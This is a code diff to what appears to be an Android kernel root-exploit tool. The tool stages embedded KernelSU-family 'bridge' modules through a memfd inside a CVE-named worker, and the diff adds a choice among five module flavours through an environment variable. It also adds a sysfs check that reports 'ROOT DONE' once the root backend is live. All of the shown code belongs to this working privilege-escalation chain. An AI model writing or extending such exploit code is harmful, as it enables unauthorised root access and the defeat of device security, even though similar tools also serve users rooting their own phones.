@@ -106,6 +106,10 @@
 #define KSU_IOCTL_GRANT_ROOT 0x4b01UL
 
 extern const unsigned char bridge_kernelsu_start[], bridge_kernelsu_end[];
+extern const unsigned char bridge_kernelsu_next_start[], bridge_kernelsu_next_end[];
+extern const unsigned char bridge_resukisu_start[], bridge_resukisu_end[];
+extern const unsigned char bridge_kowsu_start[], bridge_kowsu_end[];
+extern const unsigned char bridge_sukisu_start[], bridge_sukisu_end[];
 
 struct ev {
     unsigned type;
@@ -2415,9 +2419,31 @@ static int ko_memfd_create_above(int lowest)
 static int ksu_prepare_module(void)
 {
     size_t size, off = 0;
-    const unsigned char *src = bridge_kernelsu_start;
-    uintptr_t bstart = (uintptr_t)bridge_kernelsu_start;
-    uintptr_t bend = (uintptr_t)bridge_kernelsu_end;
+    const char *flavor = getenv("RMGU_FLAVOR");
+    const unsigned char *src;
+    uintptr_t bstart, bend;
+
+    if (flavor && strcmp(flavor, "kernelsu") == 0) {
+        bstart = (uintptr_t)bridge_kernelsu_start;
+        bend = (uintptr_t)bridge_kernelsu_end;
+    } else if (flavor && strcmp(flavor, "kernelsu-next") == 0) {
+        bstart = (uintptr_t)bridge_kernelsu_next_start;
+        bend = (uintptr_t)bridge_kernelsu_next_end;
+    } else if (flavor && strcmp(flavor, "resukisu") == 0) {
+        bstart = (uintptr_t)bridge_resukisu_start;
+        bend = (uintptr_t)bridge_resukisu_end;
+    } else if (flavor && strcmp(flavor, "kowsu") == 0) {
+        bstart = (uintptr_t)bridge_kowsu_start;
+        bend = (uintptr_t)bridge_kowsu_end;
+    } else if (flavor && strcmp(flavor, "sukisu") == 0) {
+        bstart = (uintptr_t)bridge_sukisu_start;
+        bend = (uintptr_t)bridge_sukisu_end;
+    } else {
+        logf("[-] Unsupported RMGU_FLAVOR for A17 bridge selection: %s\n",
+             flavor ? flavor : "(null)");
+        return -1;
+    }
+    src = (const unsigned char *)bstart;
 
     if (bend <= bstart) {
         logf("[-] RMGU bridge image is empty\n");
@@ -2451,8 +2477,8 @@ static int ksu_prepare_module(void)
     unsetenv("CVE_KSU_PATCHED");
     unsetenv("CVE_KSU_FD");
     unsetenv("CVE_KSU_STOCK_MEMFD");
-    logf("[ksu] staged RMGU android13-5.15 KernelSU bridge memfd=%d size=%zu\n",
-         g_ko_memfd, size);
+    logf("[ksu] staged RMGU android13-5.15 bridge (%s) memfd=%d size=%zu\n",
+         flavor, g_ko_memfd, size);
     return 0;
 }
 
@@ -3892,7 +3918,8 @@ static int cve98260_worker_main(int argc, char **argv)
             while (now_ms() - t0 < 30000L) {
                 static const char *const sysfs_ko[] = {
                     "/sys/module/kernelsu", "/sys/module/ksunext",
-                    "/sys/module/sukisu", "/sys/module/resukisu", "/sys/module/ksu",
+                    "/sys/module/sukisu", "/sys/module/resukisu",
+                    "/sys/module/kowsu", "/sys/module/ksu",
                 };
                 int live = 0;
                 size_t k;
@@ -3918,7 +3945,8 @@ static int cve98260_worker_main(int argc, char **argv)
                 usleep(200000);
             }
             if (outcome == 0) {
-                logf("[rmgu] KernelSU backend is live\n");
+                const char *live_flavor = getenv("RMGU_FLAVOR");
+                logf("[rmgu] %s backend is live\n", live_flavor ? live_flavor : "backend");
                 logf("ROOT DONE\n");
                 g_status_sent = 1;
                 logf("KSU_CHAIN_OK\n");
